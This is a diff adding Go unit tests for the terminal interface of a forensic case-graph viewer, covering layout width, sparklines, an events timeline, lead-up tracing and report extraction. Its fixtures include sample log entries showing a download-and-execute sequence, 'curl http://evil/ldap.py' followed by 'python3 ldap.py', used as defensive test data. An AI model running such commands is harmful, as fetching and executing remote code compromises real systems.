@@ -18,9 +18,79 @@ func TestClipAndPadRunes(t *testing.T) {
 	}
 }
 
+func TestVisibleRuneLenAndRenderBoxAlignment(t *testing.T) {
+	styled := ansiAccent + "hello" + ansiReset + " " + ansiRed + "world" + ansiReset
+	if got := visibleRuneLen(styled); got != 11 {
+		t.Fatalf("expected visible length 11, got %d", got)
+	}
+	box := renderBox("Events (2)", "FINDINGS", []string{styled, "short"}, 40, 5, true, ansiAccent)
+	if len(box) != 5 {
+		t.Fatalf("expected box height 5, got %d", len(box))
+	}
+	for i, ln := range box {
+		if got := visibleRuneLen(ln); got != 40 {
+			t.Fatalf("line %d width mismatch: got %d, want 40 (%q)", i, got, ln)
+		}
+	}
+	spark := renderSparkline([]int{0, 2, 5, 10, 3, 1}, 12)
+	if got := visibleRuneLen(spark); got != 12 {
+		t.Fatalf("expected sparkline width 12, got %d", got)
+	}
+}
+
+func TestRenderEventsAndLeadupView(t *testing.T) {
+	app := &AppState{
+		DBPath:     "case.db",
+		ActiveView: ViewEvents,
+		FocusPane:  PaneEventList,
+		Summary: GraphSummary{
+			DBPath:     "case.db",
+			Events:     12,
+			Findings:   3,
+			Nodes:      4,
+			Edges:      5,
+			Traces:     1,
+			HostsCount: 2,
+			SevCounts:  map[string]int{"critical": 1, "high": 1, "medium": 1},
+			Sparkline:  []int{1, 2, 5, 3, 8, 2},
+			TimeStart:  "2026-12-01 10:00:00",
+			TimeEnd:    "2026-12-01 10:15:00",
+		},
+		Events: []EventListItem{
+			{ID: 1, TS: "2026-12-01 10:00:00", Host: "web01", Source: "auth.log", Text: "curl http://evil/ldap.py -o ldap.py", Severity: "high", RuleName: "curl"},
+			{ID: 2, TS: "2026-12-01 10:02:00", Host: "web01", Source: "auth.log", Text: "python3 ldap.py", Severity: "critical", RuleName: "exec"},
+		},
+		SelectedEventIdx: 1,
+		PinnedEvents:     map[int]bool{2: true},
+		Leadup: &EventLeadup{
+			Target:      EventListItem{ID: 2, TS: "2026-12-01 10:02:00", Host: "web01", Text: "python3 ldap.py"},
+			LinkedNodes: []Node{{ID: 1, NodeType: "artifact", Label: "ldap.py"}},
+			Steps: []LeadupStep{
+				{StepIndex: 1, EventID: 1, Stage: "trace", Reason: "TRACE:ORIGIN-001", TS: "2026-12-01 10:00:00", Host: "web01", Text: "curl http://evil/ldap.py -o ldap.py"},
+				{StepIndex: 2, EventID: 2, Stage: "target", Reason: "TARGET EVENT", IsTarget: true, TS: "2026-12-01 10:02:00", Host: "web01", Text: "python3 ldap.py"},
+			},
+		},
+		LeadupSelIdx: 1,
+	}
+
+	out := RenderScreen(app, 110, 32)
+	for _, needle := range []string{"MOTLHALA CASE GRAPH", "[1] Events & Trace", "Activity Timeline", "PIN:1", "TRACE:ORIGIN-001", "TARGET", "python3 ldap.py", "↓"} {
+		if !strings.Contains(out, needle) {
+			t.Fatalf("expected events view to contain %q", needle)
+		}
+	}
+
+	app.openExtractModal()
+	outExt := RenderScreen(app, 110, 32)
+	if !strings.Contains(outExt, "Extract Copyable Report / CSV") || !strings.Contains(outExt, "pinned") {
+		t.Fatalf("expected smart extract modal pre-filled for pinned events")
+	}
+}
+
 func TestRenderThreePaneLayoutAndModal(t *testing.T) {
 	app := &AppState{
-		DBPath: "case.db",
+		DBPath:     "case.db",
+		ActiveView: ViewGraph,
 		Summary: GraphSummary{
 			DBPath: "case.db",
 			Nodes:  2,
@@ -114,7 +184,6 @@ func TestParseKeysMultiAndSS3(t *testing.T) {
 		}
 	}
 
-	// Partial UTF-8 sequence should pause without consuming trailing incomplete bytes
 	partial := []byte{'a', 0xc3}
 	evs2, c2 := parseKeys(partial)
 	if c2 != 1 || len(evs2) != 1 || evs2[0].Rune != 'a' {
@@ -124,7 +193,8 @@ func TestParseKeysMultiAndSS3(t *testing.T) {
 
 func TestInspectorCacheAndCappedHeader(t *testing.T) {
 	app := &AppState{
-		DBPath: "case.db",
+		DBPath:     "case.db",
+		ActiveView: ViewGraph,
 		Nodes: []Node{
 			{ID: 1, NodeKey: "host:web01", NodeType: "host", Label: "web01", Severity: "high"},
 		},
